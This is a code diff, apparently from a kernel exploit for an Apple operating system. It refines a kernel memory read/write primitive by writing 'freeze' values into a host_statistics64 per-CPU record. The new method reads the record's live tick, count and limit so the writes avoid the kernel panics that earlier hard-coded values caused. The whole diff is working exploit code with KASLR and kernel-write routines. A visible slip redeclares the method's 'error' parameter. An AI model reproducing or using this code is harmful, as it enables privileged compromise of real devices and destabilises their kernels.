@@ -806,6 +806,11 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
     BOOL _kaslrOnly;
     BOOL _suppressLogging;
     uint64_t _kaslrStartTicks;
+    BOOL _freezeInProgress;
+    uint64_t _frozenTick;
+    uint64_t _frozenCount;
+    uint64_t _liveFreezeCount;
+    uint64_t _frozenControl;
     BOOL _bulkReadSessionActive;
     uint64_t _bulkReadControl;
     uint64_t _bulkReadOriginalData;
@@ -924,6 +929,10 @@ static BOOL RelayBytesEqual(NSData *left, NSData *right,
                          error:(NSError **)error;
 - (BOOL)repairBulkReadPrimaryPointer:(NSString *)phase
                                error:(NSError **)error;
+- (BOOL)preparePlausibleFreezeValuesForControl:(uint64_t)control
+                                          tick:(uint64_t *)tickOut
+                                         count:(uint64_t *)countOut
+                                         error:(NSError **)error;
 - (BOOL)runProofWithError:(NSError **)error;
 - (BOOL)runSocketMbufProbeKeepingCarrier:(BOOL)keepCarrier
                                   error:(NSError **)error;
@@ -3515,12 +3524,29 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     NSData *relayBefore = primeSnapshot;
     if (!_readPrimeOnly) {
         NSError *freezeError = nil;
+        /* Plausible freeze values (see preparePlausibleFreezeValues): the
+         * absurd 0xffffffffffffffff/0x100 pair makes the kernel park a
+         * garbage snapshot pointer in the record, and the next statistics
+         * caller dereferences it. */
+        uint64_t freezeTick = 0, freezeCount = 0;
+        BOOL liveReadable = [self
+            preparePlausibleFreezeValuesForControl:control tick:&freezeTick
+                                             count:&freezeCount
+                                             error:&freezeError];
+        [self emit:[NSString stringWithFormat:
+            @"KREAD FREEZE tick=%@ count=%@ readable=%d",
+            Hex64(freezeTick), Hex64(freezeCount), liveReadable ? 1 : 0]];
         BOOL freezeLast = [self write64MaxAtAddress:control
-                                              value:UINT64_MAX
+                                              value:freezeTick
                                               error:&freezeError];
-        BOOL freezeCurrent = freezeLast &&
-            [self write64MaxAtAddress:control + 8 value:0x100
-                                error:&freezeError];
+        BOOL freezeCurrent = freezeLast;
+        if (freezeCurrent && liveReadable && _liveFreezeCount >= freezeCount) {
+            [self emit:@"KREAD FREEZE count skipped"];
+        } else {
+            freezeCurrent = freezeCurrent &&
+                [self write64MaxAtAddress:control + 8 value:freezeCount
+                                    error:&freezeError];
+        }
         if (!freezeCurrent) {
             NSError *ignored = nil;
             [self zero64AtAddress:control + 8 error:&ignored];
@@ -4120,12 +4146,30 @@ static void KSLideLogToContext(void *opaque, const char *message) {
         _profile->bulkReadAckCount]];
 
     NSError *freezeError = nil;
-    BOOL freezeLast = [self write64MaxAtAddress:control
-                                          value:UINT64_MAX
+    uint64_t freezeTick = 0, freezeCount = 0;
+    BOOL liveReadable = [self
+        preparePlausibleFreezeValuesForControl:control tick:&freezeTick
+                                         count:&freezeCount
+                                         error:&freezeError];
+    [self emit:[NSString stringWithFormat:
+        @"KBULK FREEZE tick=%@ count=%@ readable=%d",
+        Hex64(freezeTick), Hex64(freezeCount), liveReadable ? 1 : 0]];
+    // Both writes stay monotonic (single max-lane store, no destructive
+    // zero phase): a zero window on the tick would flip callers to the live
+    // path and a zero window on the count races our own freeze.
+    BOOL freezeLast = [self write64MaxAtAddress:control value:freezeTick
                                           error:&freezeError];
-    BOOL freezeCurrent = freezeLast &&
-        [self write64MaxAtAddress:control + 8 value:0x100
-                            error:&freezeError];
+    BOOL freezeCurrent = freezeLast;
+    if (freezeCurrent && liveReadable && _liveFreezeCount >= freezeCount) {
+        // The call counter is already at or beyond the limit: the cached
+        // branch is active and rewriting it would only churn the record.
+        [self emit:[NSString stringWithFormat:
+            @"KBULK FREEZE count skipped (live count already >= limit)"]];
+    } else {
+        freezeCurrent = freezeCurrent &&
+            [self write64MaxAtAddress:control + 8 value:freezeCount
+                                error:&freezeError];
+    }
     if (!freezeCurrent) {
         NSError *cleanupError = nil;
         BOOL cleaned = [self endBulkReadSessionWithError:&cleanupError];
@@ -4173,6 +4217,64 @@ static void KSLideLogToContext(void *opaque, const char *message) {
     [_transport beginBufferedJournal];
     _bulkReadBufferedLogging = YES;
     return YES;
+}
+
+/* Freeze values for the host_statistics64 per-CPU record.  The kernel's
+ * cached-copy branch needs a fresh tick and a call count at or above the
+ * record's own limit, but the eight identical panics show that absurd
+ * values (0xffffffffffffffff at the tick, 0x100 at the count) make the
+ * kernel park a garbage snapshot pointer (0xffffffff660000f0) into
+ * [control+0x18], and the next statistics caller dereferences it.  Read the
+ * live tick, count and limit of the specific record once with the sealed
+ * path, then keep pushing the tick ahead of its freshness window with
+ * monotonic increments.  The sealed reads recurse into the freeze block, so
+ * the first measurement runs under a depth guard with the legacy values. */
+- (BOOL)preparePlausibleFreezeValuesForControl:(uint64_t)control
+                                          tick:(uint64_t *)tickOut
+                                         count:(uint64_t *)countOut
+                                         error:(NSError **)error {
+    if (_freezeInProgress) {
+        *tickOut = UINT64_MAX;
+        *countOut = 0x100;
+        return NO;
+    }
+    if (_frozenTick != 0 && _frozenControl == control) {
+        _frozenTick += 0x8000;
+        *tickOut = _frozenTick;
+        *countOut = _frozenCount;
+        return YES;
+    }
+    _freezeInProgress = YES;
+    uint64_t liveTick = 0, liveCount = 0, liveLimit = 0;
+    NSError *error = nil;
+    BOOL readable =
+        [self cleanReadAtAddress:control output:&liveTick
+                            size:sizeof(liveTick) error:&error] &&
+        [self cleanReadAtAddress:control + 8 output:&liveCount
+                            size:sizeof(liveCount) error:&error] &&
+        [self cleanReadAtAddress:control + 0x10 output:&liveLimit
+                            size:sizeof(liveLimit) error:&error];
+    _freezeInProgress = NO;
+    if (readable && liveTick != 0 && liveTick < UINT64_MAX - 0x10000) {
+        _frozenTick = liveTick + 0x8000;
+    } else {
+        _frozenTick = UINT64_MAX;
+    }
+    if (readable && liveLimit != 0 && liveLimit < 0x10000) {
+        _frozenCount = liveLimit + 1;
+    } else {
+        _frozenCount = 0x100;
+    }
+    _liveFreezeCount = readable ? liveCount : 0;
+    _frozenControl = control;
+    [self emit:[NSString stringWithFormat:
+        @"KRW FREEZE BASE control=%@ live tick=%@ count=%@ limit=%@ -> "
+        "tick=%@ count=%@ readable=%d", Hex64(control), Hex64(liveTick),
+        Hex64(liveCount), Hex64(liveLimit), Hex64(_frozenTick),
+        Hex64(_frozenCount), readable ? 1 : 0]];
+    *tickOut = _frozenTick;
+    *countOut = _frozenCount;
+    return readable;
 }
 
 - (BOOL)repairBulkReadPrimaryPointer:(NSString *)phase
